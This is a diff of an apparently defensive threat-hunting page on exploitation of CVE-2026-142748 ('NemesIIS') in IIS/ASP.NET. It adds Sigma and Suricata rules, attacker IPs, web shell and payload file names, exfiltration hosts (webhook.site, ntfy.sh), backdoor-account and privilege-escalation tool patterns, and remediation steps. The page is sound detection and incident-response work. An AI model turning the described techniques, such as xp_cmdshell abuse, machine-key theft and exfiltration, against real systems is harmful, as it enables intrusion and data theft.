+description: Command lines and payload file names from NemesIIS (CVE-2026-142748) exploitation in December 2026, published by Huntress, Field Effect (with Sophos's markers), Bitdefender, Rapid7 and Arctic Wolf or seen first-hand by the zevaryx cybersec hub.
 references:
   - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
   - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
   - https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748
   - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+  - https://arcticwolf.com/resources/blog/nemesiis-cve-2026-142748-unauthenticated-remote-code-execution-in-asp-net-on-net-framework-exploited/
 author: zevaryx cybersec hub
 date: 2026-12-09
 tags:
@@ -822,6 +943,28 @@ detection:
       - '45.86.68.64'
       - '45.248.9.172'
       - '179.43.175.22'
+      - 'NEMESIISr1vuo'
+      - 'webhook.site'
+      - 'ntfy.sh'
+      - '\mjPPoTab\'
+      - '\wiLpaAn7\'
+      - 'r399db.txt'
+      - 'n1407d89c.txt'
+      - '/sb.bat'
+      - 'MARKEROK'
+      - 'msftconnecttest.com'
+      - '\WinHost\winhost.exe'
+      - '\Users\Public\updater.exe'
+      - '\Users\Public\client.exe'
+      - '\Users\Public\ws.b64'
+      - '\Users\Public\pot.ps1'
+      - '\Temp\b.dat'
+      - '[char]47'
+      - 'DefaultAppPool.config'
+  selection_stager2:
+    CommandLine|re: '(?i)echo M\d{10}k|cve\.exe_\d+\.b64|appsettings[^\s\\/]*\.json'
+  selection_account:
+    CommandLine|re: '(?i)\bnet1?(\.exe)?\s+user\s+svc_iis\S*\s.*/add'
   selection_certutil:
     Image|endswith: '\certutil.exe'
     CommandLine|contains:
@@ -841,6 +984,7 @@ detection:
       - '\Windows\Temp\svc.exe'
       - '\netsvc.exe'
       - '\AGHelper_x64.exe'
+      - '\ProgramData\pwsh.exe'
   selection_kbfile:
     CommandLine|re: '(?i)\\Temp\\KB\d+\.tmp'
   selection_tokens:
@@ -862,7 +1006,7 @@ level: high
 title: Connection to NemesIIS Campaign Infrastructure (CVE-2026-142748)
 id: 741f08b2-3623-48ea-89bb-79e6613fcd7e
 status: experimental
-description: Connections to the Cobalt Strike, stager, payload, miner and reverse-shell servers Bitdefender, Rapid7, Huntress and Field Effect tied to NemesIIS (CVE-2026-142748) exploitation in December 2026, and PowerShell connecting out on port 4999.
+description: Connections to the Cobalt Strike, stager, payload, miner and reverse-shell servers Bitdefender, Rapid7, Huntress and Field Effect tied to NemesIIS (CVE-2026-142748) exploitation in December 2026, PowerShell connecting out on port 4999 or 5999, and the IIS worker or a shell calling webhook.site or ntfy.sh, which Arctic Wolf saw used to send data out.
 references:
   - https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748
   - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
@@ -897,6 +1041,12 @@ detection:
       - '104.243.43.115'
       - '149.56.17.168'
       - '132.243.175.158'
+      - '130.94.109.54'
+      - '149.104.83.63'
+      - '154.66.106.155'
+      - '130.12.182.25'
+      - '91.92.43.233'
+      - '104.223.123.137'
   selection_dns:
     DestinationHostname|endswith:
       - '45-39-198-18.sslip.io'
@@ -911,10 +1061,23 @@ detection:
       - '\powershell.exe'
       - '\pwsh.exe'
       - '\sqlps.exe'
-    DestinationPort: 4999
+    DestinationPort:
+      - 4999
+      - 5999
+  selection_exfil:
+    Image|endswith:
+      - '\w3wp.exe'
+      - '\cmd.exe'
+      - '\powershell.exe'
+      - '\pwsh.exe'
+      - '\curl.exe'
+    DestinationHostname|endswith:
+      - 'webhook.site'
+      - 'ntfy.sh'
   condition: 1 of selection_*
 falsepositives:
   - Other software using port 21053
+  - Scripts that legitimately post to webhook.site or ntfy.sh (selection_exfil)
 level: high
 ---
 title: Print Spooler Named Pipe Impersonation Seen in NemesIIS Exploitation (CVE-2026-142748)
@@ -965,6 +1128,7 @@ detection:
     ScriptBlockText|contains:
       - '/Wmdrb'
       - 'Invoke-ConPtyShell'
+      - 'GodPotato'
   selection_comment:
     ScriptBlockText|startswith: '&lt;# Validate cluster'
   selection_amsi:
@@ -981,10 +1145,11 @@ level: high
 title: NemesIIS Web Shell and Persistence Files (CVE-2026-142748)
 id: 6f2d9c41-3b7e-4a58-9e0d-2c5b8a17f4e3
 status: experimental
-description: Web shell, payload and persistence file names Huntress and Field Effect saw after NemesIIS (CVE-2026-142748) exploitation in December 2026. Web shells written to disk survive the .NET Framework update.
+description: Web shell, payload and persistence file names Huntress, Field Effect, Arctic Wolf, Bitdefender and Kaseya saw after NemesIIS (CVE-2026-142748) exploitation in December 2026. Web shells written to disk survive the .NET Framework update.
 references:
   - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
   - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
+  - https://www.kaseya.com/blog/nemes-iis-cve-2026-142748-active-exploitation-of-iis-servers-running-asp-net/
 author: zevaryx cybersec hub
 date: 2026-12-10
 tags:
@@ -1007,6 +1172,20 @@ detection:
       - '\Users\Public\AGHelper_x64.exe'
       - '\m15.dll'
       - '\Windows\Temp\s.b64'
+      - '\inetpub\wwwroot\ant.aspx'
+      - '\resp1a2b3.aspx'
+      - '\nms_k7p.aspx'
+      - '\inetpub\wwwroot\r399db.txt'
+      - '\Windows\Temp\.X83d322-u'
+      - '\ProgramData\pwsh.exe'
+      - '\Windows\Temp\b.dat'
+      - '\ProgramData\WinHost\winhost.exe'
+      - '\Users\Public\updater.exe'
+      - '\Users\Public\client.exe'
+      - '\Users\Public\ws.b64'
+      - '\Users\Public\pot.ps1'
+  selection_kaseya:
+    TargetFilename|re: '(?i)\\inetpub\\wwwroot\\(health|svc_[a-z0-9]{6})\.aspx$|\\cve\.exe_\d+\.b64$'
   selection_svccmd:
     TargetFilename|re: '(?i)\\[0-9a-f]{8}_svc\.cmd$'
   selection_python:
@@ -1014,6 +1193,7 @@ detection:
   condition: 1 of selection_*
 falsepositives:
   - Nine-character page names made of hex letters (selection_shell); review by hand
+  - A real health-check page named health.aspx (selection_kaseya)
 level: high
 ---
 title: NemesIIS Run-Key Persistence and Miner Defender Exclusion (CVE-2026-142748)
@@ -1042,20 +1222,48 @@ detection:
   condition: 1 of selection_*
 falsepositives:
   - Unlikely
-level: high</code></pre>
+level: high
+---
+title: IIS Worker Compiling VB.NET Source (NemesIIS, CVE-2026-142748)
+id: 60d5d2ea-e294-4896-b7b9-0494ab86d237
+status: experimental
+description: w3wp.exe writing an App_Web_*.vb source file, which Arctic Wolf saw when NemesIIS (CVE-2026-142748) payloads were compiled in December 2026. Every working exploit compiles VB.NET, whatever its payload does.
+references:
+  - https://arcticwolf.com/resources/blog/nemesiis-cve-2026-142748-unauthenticated-remote-code-execution-in-asp-net-on-net-framework-exploited/
+  - https://zevaryx.github.io/cybersec-hub/news/breaking/nemesiis/
+author: zevaryx cybersec hub
+date: 2026-12-10
+tags:
+  - attack.initial-access
+  - attack.t1190
+  - cve.2026-142748
+logsource:
+  category: file_event
+  product: windows
+detection:
+  selection:
+    Image|endswith: '\w3wp.exe'
+    TargetFilename|re: '(?i)\\App_Web_[^\\]*\.vb$'
+  condition: selection
+falsepositives:
+  - Sites written in VB.NET compile pages the same way, after a deployment or an application pool recycle. Baseline first.
+level: medium</code></pre>
 
     <h3 id="hunt-suricata">Suricata (network sensors)</h3>
-    <p>From the beacon settings Rapid7 published: its user agent and paths, the cookie that carries its check-in data, and the parameter on its uploads. The fourth flags any connection to the range Bitdefender lists, the fifth and sixth cover the servers in Huntress's second update, and the rest cover the payload, miner and command servers Huntress and Field Effect have listed since. The Python implant gets its server's address from the Ethereum blockchain, so there's no fixed address to write a rule for. Local rule IDs: renumber them if they clash with yours.</p>
+    <p>From the beacon settings Rapid7 published: its user agent and paths, the cookie that carries its check-in data, and the parameter on its uploads. The fourth flags any connection to the range Bitdefender lists, the fifth and sixth cover the servers in Huntress's second update, the seventh to tenth cover the payload, miner and command servers Huntress and Field Effect have listed since, and the last three catch your own server answering an exploit check with Arctic Wolf's or Searchlight's marker headers. Those only work where the sensor sees decrypted traffic, behind a TLS-terminating load balancer for example. The Python implant gets its server's address from the Ethereum blockchain, so there's no fixed address to write a rule for. Local rule IDs: renumber them if they clash with yours.</p>
     <pre class="code"><code>alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: Firefox 3.6 user agent and /Swagger/ path"; flow:established,to_server; http.user_agent; content:"rv:1.9.2) Gecko/20100115 Firefox/3.6"; http.uri; content:"/Swagger/"; startswith; content:"/ver2/"; distance:0; content:"/cloud/"; distance:0; reference:url,www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/; classtype:trojan-activity; sid:1000001; rev:1;)
 alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: check-in cookie"; flow:established,to_server; http.method; content:"GET"; http.cookie; content:"8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY="; classtype:trojan-activity; sid:1000002; rev:1;)
 alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: result upload"; flow:established,to_server; http.method; content:"POST"; http.uri; content:"/Swagger/"; startswith; content:"_SAGVRQVD="; distance:0; classtype:trojan-activity; sid:1000003; rev:1;)
 alert tcp $HOME_NET any -&gt; 38.33.137.0/24 any (msg:"NemesIIS campaign: connection to 38.33.137.0/24 (Bitdefender)"; flow:to_server; flags:S; threshold:type limit,track by_src,count 1,seconds 3600; classtype:trojan-activity; sid:1000004; rev:1;)
 alert dns $HOME_NET any -&gt; any any (msg:"NemesIIS campaign: DNS lookup of Huntress's loader C2 (sslip.io name)"; dns.query; content:"45-39-198-18.sslip.io"; nocase; endswith; classtype:trojan-activity; sid:1000005; rev:1;)
 alert tcp $HOME_NET any -&gt; [129.226.91.205,38.102.85.181,45.39.198.18] any (msg:"NemesIIS campaign: connection to a Huntress-listed shell or loader server"; flow:to_server; flags:S; threshold:type limit,track by_src,count 1,seconds 3600; classtype:trojan-activity; sid:1000006; rev:1;)
-alert tcp $HOME_NET any -&gt; [179.43.175.22,45.248.9.172,45.86.68.64,134.255.225.217,38.242.137.130,180.71.194.241,59.96.60.100,104.243.43.115,149.56.17.168,132.243.175.158] any (msg:"NemesIIS campaign: connection to a payload, miner or staging server (Huntress, Field Effect)"; flow:to_server; flags:S; threshold:type limit,track by_src,count 1,seconds 3600; classtype:trojan-activity; sid:1000007; rev:1;)
+alert tcp $HOME_NET any -&gt; [179.43.175.22,45.248.9.172,45.86.68.64,134.255.225.217,38.242.137.130,180.71.194.241,59.96.60.100,104.243.43.115,149.56.17.168,132.243.175.158,130.94.109.54,149.104.83.63,154.66.106.155,130.12.182.25,91.92.43.233,104.223.123.137] any (msg:"NemesIIS campaign: connection to a payload, miner or staging server (Huntress, Field Effect, Bitdefender)"; flow:to_server; flags:S; threshold:type limit,track by_src,count 1,seconds 3600; classtype:trojan-activity; sid:1000007; rev:1;)
 alert dns $HOME_NET any -&gt; any any (msg:"NemesIIS campaign: DNS lookup of TDGate command server 888317.xyz"; dns.query; content:"888317.xyz"; nocase; endswith; classtype:trojan-activity; sid:1000008; rev:1;)
 alert dns $HOME_NET any -&gt; any any (msg:"NemesIIS campaign: DNS lookup of security-tool killer host (nip.io name)"; dns.query; content:"179.43.175.22.nip.io"; nocase; endswith; classtype:trojan-activity; sid:1000009; rev:1;)
-alert dns $HOME_NET any -&gt; any any (msg:"NemesIIS campaign: DNS lookup of TDGate configuration and mining host"; dns.query; content:"f1push-eino.workers.dev"; nocase; endswith; classtype:trojan-activity; sid:1000010; rev:1;)</code></pre>
+alert dns $HOME_NET any -&gt; any any (msg:"NemesIIS campaign: DNS lookup of TDGate configuration and mining host"; dns.query; content:"f1push-eino.workers.dev"; nocase; endswith; classtype:trojan-activity; sid:1000010; rev:1;)
+alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS exploit check: X-NemesIIS header in a response from your server (Arctic Wolf)"; flow:established,to_client; http.header; content:"X-NemesIIS|3a|"; nocase; classtype:web-application-attack; sid:1000011; rev:1;)
+alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS exploit check: X-VulTriggered header in a response from your server (Arctic Wolf)"; flow:established,to_client; http.header; content:"X-VulTriggered|3a|"; nocase; classtype:web-application-attack; sid:1000012; rev:1;)
+alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS exploit check: hackedhacked marker in a response from your server (Searchlight proof of concept)"; flow:established,to_client; http.header; content:"hackedhacked"; classtype:web-application-attack; sid:1000013; rev:1;)</code></pre>
     <p class="muted-note">Cobalt Strike changes all of these with a new profile, so they catch this campaign, not the tool. Corelight and VulnCheck publish rules for the exploit request itself; see <a href="#sources">Sources</a>.</p>
 
     <h3 id="hunt-osquery">osquery (fleet-wide checks)</h3>
@@ -1096,6 +1304,7 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
       <li><b>Look for persistence.</b> New or changed <code>.aspx</code>, <code>.ashx</code>, <code>.asmx</code> and <code>.config</code> files in every site's folders, not just <code>C:\inetpub\wwwroot</code> (web shells survive the patch), new IIS modules and handlers, new local or domain accounts, and new scheduled tasks. Cobalt Strike runs in memory, so also check for <code>werfault.exe</code> or <code>svchost.exe -k wksvc</code> talking to the internet, and connections to <code>38.33.137.0/24</code>.</li>
       <li><b>Rotate secrets.</b> Everything the application pool could read: connection strings, service account passwords, cloud keys, API tokens. Attackers have been seen searching for exactly these. On a cloud VM, also treat the machine's own role as exposed: Huntress and Field Effect saw attackers asking the metadata service for AWS, Google Cloud and Azure credentials, so review what the instance role or managed identity can reach and check your cloud logs for its use from elsewhere. <a href="NemesIIS_LeakScope.ps1" download>NemesIIS_LeakScope.ps1</a> helps scope it.</li>
       <li><b>Regenerate ASP.NET machine keys</b> if the server was exploited at all, or was missing the iis2bleed fix. Rapid7 has seen attackers copy them "to establish persistence after a patch": with the key they can forge ViewState and run code on a fully patched server. That includes keys set in <code>web.config</code> and the ones ASP.NET generates itself, kept under <code>HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys</code>. Patch first: a key rotated while a leak still works can be stolen again. In a web farm, every node needs the new key. Huntress has seen a DLL steal the key from memory on Remote Desktop gateways and says regenerating it is "the best remediation measure here (even if patches have already been applied)". Field Effect adds: invalidate existing sign-in sessions too, "whether or not key theft is confirmed". Canada's Cyber Centre also advises rotating machine keys.</li>
+      <li><b>Check the SQL Servers it talks to.</b> Bitdefender saw connection strings from an IIS server used to turn on <code>xp_cmdshell</code> on internal SQL Servers. On each one the application connects to, look for event 15457 in the Application log and for <code>sqlservr.exe</code> starting shells (queries below), and change those connection strings' passwords.</li>
       <li><b>If it was a domain controller</b>, treat domain credentials as exposed and look for their use elsewhere: Huntress saw a hands-on attacker on one, and Field Effect says investigations "can extend to credential use and lateral movement across the domain".</li>
       <li><b>Rebuild if it went past discovery.</b> Huntress: "If you find anything beyond basic discovery commands, rebuilding the server from a known-good backup is safer than trying to clean it in place." Install both December updates before it goes back online.</li>
     </ol>
@@ -1164,6 +1373,7 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
     <h2 id="updates-h">Update log</h2>
     <p class="muted-note">Newest first. Every update also appears in the <a href="../../../feed.xml">RSS feed</a>.</p>
     <ol class="update-log">
+      <li id="u-2026-12-10-1736"><time datetime="2026-12-10T17:36:00-07:00">10 Dec 2026, 17:36 MST</time> Added <a href="#arcticwolf">Arctic Wolf</a>: 34,794 exploit attempts, the compiler footprint every working exploit leaves (<code>App_Web_*.vb</code>, <code>vbc.exe</code>, <code>cvtres.exe</code>), machine keys read from memory, web shell names, a <code>svc_iis*</code> backdoor account, and data sent out through webhook.site and ntfy.sh. Corrected the <a href="#firsthand">first-hand section</a>: Bitdefender has since reported the same dump of AI-service environment variables, and Field Effect and Huntress similar keyword searches, so it no longer says these go beyond the published reports. Added Bitdefender's 10 December update: settings files taken whole, a <code>svc_iis</code> backdoor administrator account, the first <a href="#compromised">lateral movement</a> (to SQL Server through <code>xp_cmdshell</code>), and six new stager and download servers; and <a href="https://www.kaseya.com/blog/nemes-iis-cve-2026-142748-active-exploitation-of-iis-servers-running-asp-net/">Kaseya</a>'s web shell names and staging files. Twenty-seven new indicator rows; every query, the checker and Test-NemesIIS.ps1 updated, with new SQL Server queries, a new Sigma rule and three new Suricata rules. Also fixed the "last updated" time at the top of this page, which had been stuck at 9 December.</li>
       <li id="u-2026-12-10-1709"><time datetime="2026-12-10T17:09:00-07:00">10 Dec 2026, 17:09 MST</time> Indicators for CVE-2026-105519: none published yet, by anyone. Added Huntress's update 6 (it reproduced the bypass in its lab but hasn't seen it exploited, and says the .NET fix doesn't cover it), Censys's count of IIS hosts with a Forms-style login (via Precursor Security), and Beazley Security's log-review advice, with a Sentinel query and a Splunk search for anonymous <code>200</code> responses on protected or oddly spelled paths. NemesIIS: Huntress's updates 5 and 6 (3,247 servers; a wave of about 100 in ten minutes), and its machine-key search commands (<code>find</code>/<code>findstr</code> for <code>validationKey</code> or <code>decryptionKey</code>, <code>appcmd list config</code>, <code>aspnet_regiis -pd</code>, <code>reg query</code> on the ASP.NET key) in the Defender, Splunk, Elastic and Sigma queries, the checker and Test-NemesIIS.ps1.</li>
       <li id="u-2026-12-10-1656"><time datetime="2026-12-10T16:56:00-07:00">10 Dec 2026, 16:56 MST</time> A second exploited IIS flaw: Microsoft's out-of-band update for <a href="#oob">CVE-2026-105519</a>, found while investigating NemesIIS, which affects apps using ASP.NET Forms authentication with access rules in their configuration. Added the updates and fixed builds, why it doesn't replace the .NET update, Microsoft's Azure Front Door stopgap, a Defender query for the alerts Microsoft lists, the timeline and CISA's 13 December deadline. Test-NemesIIS.ps1 now checks the out-of-band update against Microsoft's fixed builds and lists sites set up the way this flaw needs. Read in full: Microsoft's advisory (through its API) and blog post, CISA's alert, the CVE and NVD records, and BleepingComputer's report.</li>
       <li id="u-2026-12-10-1040"><time datetime="2026-12-10T10:40:00-07:00">10 Dec 2026, 10:40 MST</time> Microsoft now says it's exploited (revision 2.1). Huntress's third and fourth updates: 3,004 servers, web shells that survive the patch, a Python implant that finds its server on the Ethereum blockchain, a Rust miner, and machine keys stolen from memory on Remote Desktop gateways. Field Effect's updates 3 to 6: a script that tries to disable security tools and sets up six kinds of persistence, web shell attempts, four more ways of delivering payloads, the TDGate payload and a Windows event 4663 detection. New indicator rows; new conditions in every query, Sigma and Suricata rule and the checker; a new 4663 query; and Test-NemesIIS.ps1 checks web shells, the new persistence, files, hashes and servers. Advice added: regenerate machine keys even after patching, invalidate sessions, and treat domain credentials as exposed if a domain controller was hit. Read in full: Huntress's indicator file, Field Effect's report through Update 6 and Microsoft's advisory data. Huntress's updates 3 and 4 we read word for word through a fetch tool, because its site blocks our downloads.</li>
@@ -1188,7 +1398,9 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
       <li>Field Effect, 9 Dec 2026: <a href="https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748">"Mass exploitation of NemesIIS (CVE-2026-142748) against IIS servers"</a> (read in full, through Update 6 of 10 Dec 2026, 06:00 UTC)</li>
       <li>VulnCheck, 8 Dec 2026: <a href="https://www.vulncheck.com/blog/cve-2026-142748-nemesiis">"CVE-2026-142748: Microsoft .NET Framework RCE Analysis"</a> (read in full, with its Snort and Suricata rules)</li>
       <li>watchTowr, 8 Dec 2026, updated 9 Dec: <a href="https://watchtowr.com/intelligence/nemesiis-microsoft-iis-remote-code-execution-cve-2026-142748/">"Microsoft IIS ASP.NET Remote Code Execution (NemesIIS CVE-2026-142748)"</a> (read in full)</li>
-      <li>Bitdefender (Martin Zugec), 9 Dec 2026: <a href="https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748">"Technical Advisory: NemesIIS Pre-Authentication RCE in IIS and ASP.NET Framework (CVE-2026-142748)"</a> and its <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">indicator file</a> (both read in full)</li>
+      <li>Bitdefender (Martin Zugec), 9 Dec 2026, updated 10 Dec: <a href="https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748">"Technical Advisory: NemesIIS Pre-Authentication RCE in IIS and ASP.NET Framework (CVE-2026-142748)"</a> and its <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">indicator file</a> (both read in full)</li>
+      <li>Kaseya, 9 Dec 2026: <a href="https://www.kaseya.com/blog/nemes-iis-cve-2026-142748-active-exploitation-of-iis-servers-running-asp-net/">"NemesIIS (CVE-2026-142748): patch and clean up IIS"</a> (read in full)</li>
+      <li>Arctic Wolf, 10 Dec 2026: <a href="https://arcticwolf.com/resources/blog/nemesiis-cve-2026-142748-unauthenticated-remote-code-execution-in-asp-net-on-net-framework-exploited/">"NemesIIS (CVE-2026-142748), Unauthenticated Remote Code Execution in ASP.NET on .NET Framework, Exploited Within Hours of Disclosure"</a> (read in full, with its indicator table)</li>
       <li>Rapid7, 9 Dec 2026, updated the same day: <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/">"NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework"</a> (read in full, with its indicators section)</li>
       <li>CERT-EU, 9 Dec 2026: <a href="https://www.cert.europa.eu/publications/security-advisories/2026-024/">Security Advisory 2026-024, "Critical Vulnerabilities in Microsoft IIS, .NET Framework and HTTP.sys"</a> (read in full)</li>
       <li>UK National Cyber Security Centre, 9 Dec 2026: <a href="https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet">"Active exploitation of vulnerability affecting Microsoft .NET Framework ASP.NET"</a>; Canadian Centre for Cyber Security, 9 Dec 2026: <a href="https://www.cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748">AL26-030</a> (both read in full)</li>
